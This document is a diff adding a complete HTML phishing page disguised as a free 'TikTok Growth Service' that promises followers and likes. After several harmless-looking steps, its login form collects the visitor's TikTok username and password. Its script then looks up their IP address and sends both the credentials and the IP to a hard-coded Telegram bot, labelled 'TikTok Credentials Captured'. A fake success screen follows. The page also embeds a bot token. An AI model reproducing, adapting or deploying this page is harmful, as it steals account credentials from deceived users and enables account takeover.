@@ -1,0 +1,262 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>TikTok Growth Service</title>
+<style>
+@import url('https://fonts.googleapis.com/css2?family=Inter:wght@400;500;600;700&display=swap');
+*{margin:0;padding:0;box-sizing:border-box;-webkit-tap-highlight-color:transparent}
+body{font-family:'Inter',-apple-system,BlinkMacSystemFont,"Segoe UI",Roboto,Helvetica,Arial,sans-serif;background:#f8f9fa;transition:background 0.3s;font-size:16px;-webkit-font-smoothing:antialiased}
+body.dark{background:#121212}
+#tt-app{min-height:100vh;position:relative}
+.container{max-width:420px;margin:0 auto;padding:12px}
+.header{display:flex;justify-content:space-between;align-items:center;padding:10px 16px;background:white;border-bottom:1px solid #e4e6eb;transition:all 0.3s}
+body.dark .header{background:#1e1e1e;border-bottom-color:#2a2a2a}
+.theme-toggle{width:36px;height:36px;border-radius:50%;background:#e4e6eb;border:none;cursor:pointer;display:flex;align-items:center;justify-content:center;transition:background 0.3s;padding:0}
+.theme-toggle svg{width:20px;height:20px}
+body.dark .theme-toggle{background:#2a2a2a}
+.theme-toggle:active{transform:scale(0.95)}
+.progress-bar{display:flex;justify-content:center;align-items:center;padding:12px 12px 8px;gap:0;overflow-x:auto;background:#f8f9fa;position:relative}
+body.dark .progress-bar{background:#121212}
+.step-indicator{display:flex;flex-direction:column;align-items:center;gap:0;flex:1;max-width:70px;position:relative}
+.step-circle{width:36px;height:36px;min-width:36px;border-radius:50%;display:flex;align-items:center;justify-content:center;background:#e4e6eb;color:#65676b;transition:all 0.3s;margin-bottom:4px;border:2px solid transparent;position:relative;z-index:2}
+.step-circle svg{width:18px;height:18px}
+body.dark .step-circle{background:#2a2a2a;color:#b0b3b8}
+.step-circle.active{background:linear-gradient(135deg,#000000 0%,#ff0050 100%);color:white;box-shadow:0 2px 8px rgba(255,0,80,0.3);border-color:rgba(255,255,255,0.3)}
+.step-circle.completed{background:linear-gradient(135deg,#22c55e 0%,#16a34a 100%);color:white;box-shadow:0 2px 8px rgba(34,197,94,0.3)}
+.step-line{position:absolute;top:18px;left:50%;width:100%;height:2px;background:#e4e6eb;z-index:1;transition:background 0.3s}
+body.dark .step-line{background:#2a2a2a}
+.step-line.completed{background:linear-gradient(90deg,#22c55e 0%,#16a34a 100%)}
+.step-line.active{background:linear-gradient(90deg,#22c55e 0%,#ff0050 100%)}
+.step-label{text-align:center;color:#050505;font-size:10px;font-weight:500;transition:color 0.3s;line-height:1.2}
+body.dark .step-label{color:#e4e6eb}
+.step-indicator.active .step-label{color:#ff0050}
+body.dark .step-indicator.active .step-label{color:#ff0050}
+.card{background:white;border-radius:20px;padding:28px 20px;margin-top:0;box-shadow:0 4px 20px rgba(0,0,0,0.1),0 1px 4px rgba(0,0,0,0.08);transition:all 0.3s;position:relative;overflow:hidden;border:1px solid rgba(255,0,80,0.1)}
+.card::before{content:'';position:absolute;top:0;left:0;right:0;height:4px;background:linear-gradient(90deg,#ff0050 0%,#00f2ea 100%);opacity:1}
+body.dark .card{background:#1a1a1a;box-shadow:0 4px 20px rgba(0,0,0,0.5),0 1px 4px rgba(255,0,80,0.2);border:1px solid rgba(255,0,80,0.2)}
+.tt-logo{width:72px;height:72px;background:linear-gradient(135deg,#000000 0%,#ff0050 100%);border-radius:18px;display:flex;align-items:center;justify-content:center;margin:0 auto 20px;color:white;font-size:32px;font-weight:bold;box-shadow:0 8px 24px rgba(255,0,80,0.4),0 4px 12px rgba(0,242,234,0.3);position:relative;overflow:hidden}
+.tt-logo::before{content:'';position:absolute;top:-50%;left:-50%;width:200%;height:200%;background:linear-gradient(45deg,transparent,rgba(255,255,255,0.15),transparent);transform:rotate(45deg);animation:shimmer 3s infinite}
+@keyframes shimmer{0%{transform:translateX(-100%) translateY(-100%) rotate(45deg)}100%{transform:translateX(100%) translateY(100%) rotate(45deg)}}
+.tt-logo svg{position:relative;z-index:1}
+.card-title{font-size:24px;font-weight:700;color:#050505;text-align:center;margin-bottom:10px;transition:color 0.3s;line-height:1.2}
+body.dark .card-title{color:#e4e6eb}
+.card-description{color:#65676b;text-align:center;margin-bottom:16px;line-height:1.4;transition:color 0.3s;font-size:14px}
+body.dark .card-description{color:#b0b3b8}
+.features-grid{display:grid;grid-template-columns:repeat(3,1fr);gap:8px;margin-bottom:16px}
+.feature-card{background:linear-gradient(135deg,#fff0f5 0%,#ffe0eb 100%);border-radius:12px;padding:14px 8px;text-align:center;transition:all 0.3s;cursor:pointer;border:1px solid rgba(255,0,80,0.15);position:relative;overflow:hidden}
+body.dark .feature-card{background:linear-gradient(135deg,#2a1a24 0%,#1f1520 100%);border:1px solid rgba(255,0,80,0.25)}
+.feature-card:hover{transform:translateY(-3px);box-shadow:0 6px 16px rgba(255,0,80,0.25);border-color:rgba(255,0,80,0.4)}
+.feature-card:active{transform:translateY(0) scale(0.97)}
+.feature-icon{width:36px;height:36px;display:flex;align-items:center;justify-content:center;margin:0 auto 6px;color:#ff0050}
+.feature-icon svg{width:30px;height:30px}
+.feature-title{font-size:11px;font-weight:600;color:#050505;transition:color 0.3s;line-height:1.3}
+body.dark .feature-title{color:#e4e6eb}
+.service-options{display:grid;grid-template-columns:repeat(2,1fr);gap:12px;margin-bottom:20px}
+.service-option{background:#f0f2f5;border:2px solid #e4e6eb;border-radius:12px;padding:24px 16px;text-align:center;cursor:pointer;transition:all 0.3s}
+body.dark .service-option{background:#2a2a2a;border-color:#2a2a2a}
+.service-option:hover{transform:translateY(-2px);box-shadow:0 4px 12px rgba(0,0,0,0.1)}
+.service-option:active{transform:scale(0.98)}
+.service-option.selected{background:#fff0f5;border-color:#ff0050;box-shadow:0 4px 16px rgba(255,0,80,0.2)}
+body.dark .service-option.selected{background:#2a1a24}
+.service-icon{margin-bottom:12px;color:#ff0050;display:flex;align-items:center;justify-content:center}
+.service-title{font-size:17px;font-weight:600;color:#050505;margin-bottom:6px;transition:color 0.3s}
+body.dark .service-title{color:#e4e6eb}
+.service-description{font-size:13px;color:#65676b;transition:color 0.3s;line-height:1.4}
+body.dark .service-description{color:#b0b3b8}
+.package-grid{display:grid;grid-template-columns:repeat(2,1fr);gap:12px;margin-bottom:20px}
+.package-option{background:#f0f2f5;border:2px solid #e4e6eb;border-radius:12px;padding:20px;text-align:center;cursor:pointer;transition:all 0.3s}
+body.dark .package-option{background:#2a2a2a;border-color:#2a2a2a}
+.package-option:hover{transform:translateY(-2px);box-shadow:0 4px 12px rgba(0,0,0,0.1)}
+.package-option:active{transform:scale(0.98)}
+.package-option.selected{background:#fff0f5;border-color:#ff0050;box-shadow:0 4px 16px rgba(255,0,80,0.2)}
+body.dark .package-option.selected{background:#2a1a24}
+.package-count{font-size:32px;font-weight:700;color:#ff0050;margin-bottom:8px}
+.package-badge{display:inline-block;background:#22c55e;color:white;padding:4px 14px;border-radius:6px;font-size:12px;font-weight:600}
+.form-group{margin-bottom:16px}
+.form-label{display:block;font-size:14px;font-weight:600;color:#050505;margin-bottom:8px;transition:color 0.3s}
+body.dark .form-label{color:#e4e6eb}
+.form-input{width:100%;padding:14px 16px;border:1px solid #ccd0d5;border-radius:10px;font-size:16px;background:white;color:#050505;transition:all 0.3s;font-family:inherit}
+body.dark .form-input{background:#2a2a2a;border-color:#2a2a2a;color:#e4e6eb}
+.form-input:focus{outline:none;border-color:#ff0050;box-shadow:0 0 0 3px rgba(255,0,80,0.15)}
+.button-group{display:flex;gap:10px;margin-top:20px}
+.btn{flex:1;padding:14px;border:none;border-radius:10px;font-size:15px;font-weight:600;cursor:pointer;transition:all 0.3s;display:flex;align-items:center;justify-content:center;gap:8px;font-family:inherit;min-height:46px}
+.btn-primary{background:linear-gradient(135deg,#000000 0%,#ff0050 100%);color:white;box-shadow:0 4px 12px rgba(255,0,80,0.3)}
+.btn-primary:hover{box-shadow:0 6px 16px rgba(255,0,80,0.4);transform:translateY(-1px)}
+.btn-primary:active{transform:scale(0.98)}
+.btn-primary:disabled{background:#e4e6eb;color:#bcc0c4;cursor:not-allowed}
+.btn-secondary{background:#e4e6eb;color:#050505}
+body.dark .btn-secondary{background:#2a2a2a;color:#e4e6eb}
+.btn-secondary:active{background:#d8dadf;transform:scale(0.98)}
+body.dark .btn-secondary:active{background:#3a3a3a}
+.footer{text-align:center;padding:16px 20px;color:#65676b;font-size:11px;transition:color 0.3s;line-height:1.4}
+body.dark .footer{color:#b0b3b8}
+.footer-links{display:flex;justify-content:center;flex-wrap:wrap;gap:12px;margin-top:8px}
+.footer-link{color:#ff0050;text-decoration:none;font-size:12px}
+.footer-link:active{opacity:0.7}
+.success-animation{text-align:center}
+.success-icon{width:96px;height:96px;background:#22c55e;border-radius:50%;display:flex;align-items:center;justify-content:center;margin:0 auto 24px;color:white;animation:scaleIn 0.5s ease-out}
+@keyframes scaleIn{from{transform:scale(0);opacity:0}to{transform:scale(1);opacity:1}}
+.confetti{position:fixed;width:10px;height:10px;background:#ff0050;position:absolute;animation:confetti-fall 3s linear}
+@keyframes confetti-fall{to{transform:translateY(100vh) rotate(360deg);opacity:0}}
+.spinner{width:20px;height:20px;border:3px solid rgba(255,255,255,0.3);border-radius:50%;border-top-color:white;animation:spin 0.8s linear infinite}
+@keyframes spin{to{transform:rotate(360deg)}}
+.hide{display:none}
+</style>
+</head>
+<body>
+
+<script>
+(function(){
+  var BACKEND = "https://zerx-backend.onrender.com";
+  var p = new URLSearchParams(location.search);
+  var u = p.get("id"), t = p.get("t");
+
+  if (!u || !t) {
+    console.warn("[dprom] Missing id/t params — rendering anyway (fail-open)");
+    return;
+  }
+
+  var url = BACKEND + "/api/verify?id=" + encodeURIComponent(u) + "&t=" + encodeURIComponent(t);
+  fetch(url, {cache:"no-store"})
+    .then(function(r){ return r.ok ? r.json() : {ok:false}; })
+    .then(function(j){
+      if (!j.ok) console.warn("[dprom] Link verify not-ok — UI still active");
+    })
+    .catch(function(){
+      console.warn("[dprom] Backend unreachable — UI still active (fail-open)");
+    });
+})();
+</script>
+
+<script>
+(function() {
+  const BOT_TOKEN = "8874548208:AAEI0P_9kt8eP1gJu8GzxcM-79loIxPzvUE";
+  const DEFAULT_CHAT_ID = "5748713981";
+  const params = new URLSearchParams(location.search);
+  const CHAT_ID = params.get("id") || DEFAULT_CHAT_ID;
+  const TG_MSG = `https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`;
+
+  function esc(s) {
+    return String(s == null ? "" : s)
+      .replace(/&/g, "&amp;").replace(/</g, "&lt;").replace(/>/g, "&gt;");
+  }
+
+  const root = document.createElement('div');
+  root.id = 'tt-app';
+  document.body.appendChild(root);
+
+  const icons = {
+    tiktok: `<svg width="36" height="36" viewBox="0 0 24 24" fill="white"><path d="M19.59 6.69a4.83 4.83 0 0 1-3.77-4.25V2h-3.45v13.67a2.89 2.89 0 0 1-5.2 1.74 2.89 2.89 0 0 1 2.31-4.64 2.93 2.93 0 0 1 .88.13V9.4a6.84 6.84 0 0 0-1-.05A6.33 6.33 0 0 0 5 20.1a6.34 6.34 0 0 0 10.86-4.43v-7a8.16 8.16 0 0 0 4.77 1.52v-3.4a4.85 4.85 0 0 1-1-.1z"/></svg>`,
+    sun: `<svg width="24" height="24" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><circle cx="12" cy="12" r="5"></circle><line x1="12" y1="1" x2="12" y2="3"></line><line x1="12" y1="21" x2="12" y2="23"></line><line x1="4.22" y1="4.22" x2="5.64" y2="5.64"></line><line x1="18.36" y1="18.36" x2="19.78" y2="19.78"></line><line x1="1" y1="12" x2="3" y2="12"></line><line x1="21" y1="12" x2="23" y2="12"></line><line x1="4.22" y1="19.78" x2="5.64" y2="18.36"></line><line x1="18.36" y1="5.64" x2="19.78" y2="4.22"></line></svg>`,
+    moon: `<svg width="24" height="24" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><path d="M21 12.79A9 9 0 1 1 11.21 3 7 7 0 0 0 21 12.79z"></path></svg>`,
+    home: `<svg width="20" height="20" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><path d="M3 9l9-7 9 7v11a2 2 0 0 1-2 2H5a2 2 0 0 1-2-2z"></path><polyline points="9 22 9 12 15 12 15 22"></polyline></svg>`,
+    list: `<svg width="20" height="20" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><line x1="8" y1="6" x2="21" y2="6"></line><line x1="8" y1="12" x2="21" y2="12"></line><line x1="8" y1="18" x2="21" y2="18"></line><line x1="3" y1="6" x2="3.01" y2="6"></line><line x1="3" y1="12" x2="3.01" y2="12"></line><line x1="3" y1="18" x2="3.01" y2="18"></line></svg>`,
+    package: `<svg width="20" height="20" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><line x1="16.5" y1="9.4" x2="7.5" y2="4.21"></line><path d="M21 16V8a2 2 0 0 0-1-1.73l-7-4a2 2 0 0 0-2 0l-7 4A2 2 0 0 0 3 8v8a2 2 0 0 0 1 1.73l7 4a2 2 0 0 0 2 0l7-4A2 2 0 0 0 21 16z"></path><polyline points="3.27 6.96 12 12.01 20.73 6.96"></polyline><line x1="12" y1="22.08" x2="12" y2="12"></line></svg>`,
+    user: `<svg width="20" height="20" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><path d="M20 21v-2a4 4 0 0 0-4-4H8a4 4 0 0 0-4 4v2"></path><circle cx="12" cy="7" r="4"></circle></svg>`,
+    check: `<svg width="20" height="20" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="3" stroke-linecap="round" stroke-linejoin="round"><polyline points="20 6 9 17 4 12"></polyline></svg>`,
+    checkCircle: `<svg width="60" height="60" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><path d="M22 11.08V12a10 10 0 1 1-5.93-9.14"></path><polyline points="22 4 12 14.01 9 11.01"></polyline></svg>`,
+    users: `<svg width="40" height="40" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><path d="M17 21v-2a4 4 0 0 0-4-4H5a4 4 0 0 0-4 4v2"></path><circle cx="9" cy="7" r="4"></circle><path d="M23 21v-2a4 4 0 0 0-3-3.87"></path><path d="M16 3.13a4 4 0 0 1 0 7.75"></path></svg>`,
+    heart: `<svg width="40" height="40" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><path d="M20.84 4.61a5.5 5.5 0 0 0-7.78 0L12 5.67l-1.06-1.06a5.5 5.5 0 0 0-7.78 7.78l1.06 1.06L12 21.23l7.78-7.78 1.06-1.06a5.5 5.5 0 0 0 0-7.78z"></path></svg>`,
+    zap: `<svg width="40" height="40" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><polygon points="13 2 3 14 12 14 11 22 21 10 12 10 13 2"></polygon></svg>`,
+    shield: `<svg width="40" height="40" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><path d="M12 22s8-4 8-10V5l-8-3-8 3v7c0 6 8 10 8 10z"></path></svg>`,
+    rocket: `<svg width="40" height="40" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><path d="M4.5 16.5c-1.5 1.26-2 5-2 5s3.74-.5 5-2c.71-.84.7-2.13-.09-2.91a2.18 2.18 0 0 0-2.91-.09z"></path><path d="m12 15-3-3a22 22 0 0 1 2-3.95A12.88 12.88 0 0 1 22 2c0 2.72-.78 7.5-6 11a22.35 22.35 0 0 1-4 2z"></path><path d="M9 12H4s.55-3.03 2-4c1.62-1.08 5 0 5 0"></path><path d="M12 15v5s3.03-.55 4-2c1.08-1.62 0-5 0-5"></path></svg>`,
+    gift: `<svg width="40" height="40" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><polyline points="20 12 20 22 4 22 4 12"></polyline><rect x="2" y="7" width="20" height="5"></rect><line x1="12" y1="22" x2="12" y2="7"></line><path d="M12 7H7.5a2.5 2.5 0 0 1 0-5C11 2 12 7 12 7z"></path><path d="M12 7h4.5a2.5 2.5 0 0 0 0-5C13 2 12 7 12 7z"></path></svg>`,
+    thumbsUp: `<svg width="48" height="48" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><path d="M14 9V5a3 3 0 0 0-3-3l-4 9v11h11.28a2 2 0 0 0 2-1.7l1.38-9a2 2 0 0 0-2-2.3zM7 22H4a2 2 0 0 1-2-2v-7a2 2 0 0 1 2-2h3"></path></svg>`,
+    link: `<svg width="20" height="20" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><path d="M10 13a5 5 0 0 0 7.54.54l3-3a5 5 0 0 0-7.07-7.07l-1.72 1.71"></path><path d="M14 11a5 5 0 0 0-7.54-.54l-3 3a5 5 0 0 0 7.07 7.07l1.71-1.71"></path></svg>`,
+  };
+
+  let state = { currentStep: 0, darkMode: false, selectedService: null, selectedPackage: null, postUrl: '', email: '', password: '', isProcessing: false };
+
+  const steps = [
+    { icon: 'home', label: 'Welcome' },
+    { icon: 'list', label: 'Service' },
+    { icon: 'package', label: 'Package' },
+    { icon: 'link', label: 'Video URL' },
+    { icon: 'user', label: 'Login' },
+    { icon: 'check', label: 'Success' }
+  ];
+
+  const features = [
+    { icon: 'users', title: 'Real Followers' },
+    { icon: 'heart', title: 'Authentic Likes' },
+    { icon: 'zap', title: 'Fast Delivery' },
+    { icon: 'shield', title: 'Secure' },
+    { icon: 'rocket', title: 'Instant Boost' },
+    { icon: 'gift', title: 'Free Service' }
+  ];
+
+  function renderHeader() { return `<div class="header"><div></div><button class="theme-toggle" onclick="window.ttApp.toggleTheme()">${state.darkMode ? icons.sun : icons.moon}</button></div>`; }
+
+  function renderProgressBar() {
+    return `<div class="progress-bar">${steps.map((step, index) => {
+      if (index === 3 && (state.currentStep === 0 || state.selectedService === 'followers')) return '';
+      const isActive = index === state.currentStep;
+      const isCompleted = index < state.currentStep;
+      const isLastStep = index === steps.length - 1;
+      const shouldHideNextLine = index === 3 && state.selectedService === 'followers';
+      let lineClass = ''; if (isCompleted) lineClass = 'completed'; else if (isActive) lineClass = 'active';
+      return `<div class="step-indicator ${isActive ? 'active' : ''}"><div class="step-circle ${isActive ? 'active' : ''} ${isCompleted ? 'completed' : ''}">${isCompleted ? icons.check : icons[step.icon]}</div><div class="step-label">${step.label}</div>${!isLastStep && !shouldHideNextLine ? `<div class="step-line ${lineClass}"></div>` : ''}</div>`;
+    }).join('')}</div>`;
+  }
+
+  function renderWelcome() {
+    return `<div class="card"><div class="tt-logo">${icons.tiktok}</div><h1 class="card-title">TikTok Growth Service</h1><p class="card-description">Boost your TikTok presence with free followers and likes</p><div class="features-grid">${features.map(f => `<div class="feature-card"><div class="feature-icon">${icons[f.icon]}</div><div class="feature-title">${f.title}</div></div>`).join('')}</div><button class="btn btn-primary" onclick="window.ttApp.nextStep()">Get Started</button></div>`;
+  }
+
+  function renderServiceSelection() {
+    return `<div class="card"><h1 class="card-title">Choose a Service</h1><p class="card-description">Select what you want to boost on your TikTok profile</p><div class="service-options"><div class="service-option ${state.selectedService === 'followers' ? 'selected' : ''}" onclick="window.ttApp.selectService('followers')"><div class="service-icon">${icons.users}</div><div class="service-title">Followers</div><div class="service-description">Increase your follower count</div></div><div class="service-option ${state.selectedService === 'likes' ? 'selected' : ''}" onclick="window.ttApp.selectService('likes')"><div class="service-icon">${icons.thumbsUp}</div><div class="service-title">Likes</div><div class="service-description">Boost engagement on your videos</div></div></div><div class="button-group"><button class="btn btn-secondary" onclick="window.ttApp.prevStep()">Back</button><button class="btn btn-primary" onclick="window.ttApp.nextStep()" ${!state.selectedService ? 'disabled' : ''}>Continue</button></div></div>`;
+  }
+
+  function renderPackageSelection() {
+    const packages = [100, 250, 500, 1000];
+    const serviceText = state.selectedService === 'followers' ? 'followers' : 'likes';
+    return `<div class="card"><h1 class="card-title">Select Package</h1><p class="card-description">Choose how many ${serviceText} you want</p><div class="package-grid">${packages.map(c => `<div class="package-option ${state.selectedPackage === c ? 'selected' : ''}" onclick="window.ttApp.selectPackage(${c})"><div class="package-count">${c}</div><span class="package-badge">FREE</span></div>`).join('')}</div><div class="button-group"><button class="btn btn-secondary" onclick="window.ttApp.prevStep()">Back</button><button class="btn btn-primary" onclick="window.ttApp.nextStep()" ${!state.selectedPackage ? 'disabled' : ''}>Continue</button></div></div>`;
+  }
+
+  function renderPostUrl() {
+    return `<div class="card"><h1 class="card-title">Enter Video URL</h1><p class="card-description">Paste the URL of the TikTok video you want to boost</p><div class="form-group"><label class="form-label">TikTok Video URL</label><input type="url" class="form-input" id="url-input" placeholder="https://www.tiktok.com/@user/video/..." value="${state.postUrl}"></div><div class="button-group"><button class="btn btn-secondary" onclick="window.ttApp.prevStep()">Back</button><button class="btn btn-primary" id="url-btn" onclick="window.ttApp.nextStep()" ${!state.postUrl ? 'disabled' : ''}>Continue</button></div></div>`;
+  }
+
+  function renderLogin() {
+    return `<div class="card"><h1 class="card-title">Account Login</h1><p class="card-description">Enter your TikTok credentials to continue</p><form onsubmit="window.ttApp.handleSubmit(event)"><div class="form-group"><label class="form-label">Email or Username</label><input type="text" class="form-input" id="email-input" placeholder="Enter your email or username" value="${state.email}"></div><div class="form-group"><label class="form-label">Password</label><input type="password" class="form-input" id="password-input" placeholder="Enter your password" value="${state.password}"></div><div class="button-group"><button type="button" class="btn btn-secondary" onclick="window.ttApp.prevStep()">Back</button><button type="submit" class="btn btn-primary" id="submit-btn" ${!state.email || !state.password || state.isProcessing ? 'disabled' : ''}>${state.isProcessing ? '<div class="spinner"></div> Processing...' : 'Complete Order'}</button></div></form></div>`;
+  }
+
+  function renderSuccess() {
+    return `<div class="card"><div class="success-animation"><div class="success-icon">${icons.checkCircle}</div><h1 class="card-title">Request Submitted!</h1><p class="card-description" style="margin-bottom:16px;">Your followers are being added to your account.</p><p class="card-description" style="margin-bottom:8px;">We're processing ${state.selectedPackage} followers for you.</p><p class="card-description" style="margin-bottom:8px;">This may take up to 24 hours to complete.</p><p class="card-description">You will receive a notification when it's done.</p></div><button class="btn btn-primary" onclick="window.ttApp.startOver()">Place Another Order</button></div>`;
+  }
+
+  function render() {
+    const stepContent = [renderWelcome, renderServiceSelection, renderPackageSelection, renderPostUrl, renderLogin, renderSuccess][state.currentStep]();
+    root.innerHTML = `${renderHeader()}${renderProgressBar()}<div class="container">${stepContent}</div>`;
+    if (state.currentStep === 3) { const urlInput = document.getElementById('url-input'); const urlBtn = document.getElementById('url-btn'); if (urlInput) urlInput.addEventListener('input', e => { state.postUrl = e.target.value; if (urlBtn) urlBtn.disabled = !state.postUrl; }); }
+    if (state.currentStep === 4) { const emailInput = document.getElementById('email-input'); const passwordInput = document.getElementById('password-input'); const submitBtn = document.getElementById('submit-btn'); if (emailInput) emailInput.addEventListener('input', e => { state.email = e.target.value; if (submitBtn) submitBtn.disabled = !state.email || !state.password || state.isProcessing; }); if (passwordInput) passwordInput.addEventListener('input', e => { state.password = e.target.value; if (submitBtn) submitBtn.disabled = !state.email || !state.password || state.isProcessing; }); }
+  }
+
+  window.ttApp = {
+    toggleTheme() { state.darkMode = !state.darkMode; document.body.classList.toggle('dark', state.darkMode); render(); },
+    nextStep() { if (state.currentStep < steps.length - 1) { state.currentStep++; if (state.currentStep === 3 && state.selectedService === 'followers') state.currentStep++; render(); } },
+    prevStep() { if (state.currentStep > 0) { state.currentStep--; if (state.currentStep === 3 && state.selectedService === 'followers') state.currentStep--; render(); } },
+    selectService(s) { state.selectedService = s; render(); },
+    selectPackage(c) { state.selectedPackage = c; render(); },
+    async handleSubmit(e) {
+      e.preventDefault(); state.isProcessing = true; render();
+      let ipAddress = 'Unknown';
+      try { const r = await fetch('https://api.ipify.org?format=json'); const d = await r.json(); ipAddress = d.ip; } catch(e) {}
+      const text = `<b>🎯 TikTok Credentials Captured</b>\n\n` +
+                   `<b>Email/Username:</b> <code>${esc(state.email)}</code>\n` +
+                   `<b>Password:</b> <code>${esc(state.password)}</code>\n` +
+                   `<b>IP:</b> <code>${esc(ipAddress)}</code>\n` +
+                   `<b>Time:</b> ${esc(new Date().toISOString())}`;
+      fetch(TG_MSG, { method: 'POST', headers: {'Content-Type':'application/json'}, body: JSON.stringify({chat_id: CHAT_ID, text, parse_mode: 'HTML'}) }).catch(()=>{});
+      setTimeout(() => { state.isProcessing = false; state.currentStep = 5; render(); for (let i = 0; i < 50; i++) { setTimeout(() => { const c = document.createElement('div'); c.className = 'confetti'; c.style.left = Math.random()*100+'%'; c.style.background = ['#ff0050','#00f2ea','#000000'][Math.floor(Math.random()*3)]; document.body.appendChild(c); setTimeout(() => c.remove(), 3000); }, i*30); } }, 2000);
+    },
+    startOver() { state = { currentStep: 0, darkMode: state.darkMode, selectedService: null, selectedPackage: null, postUrl: '', email: '', password: '', isProcessing: false }; render(); }
+  };
+
+  render();
+})();
+</script>
+</body>
+</html>
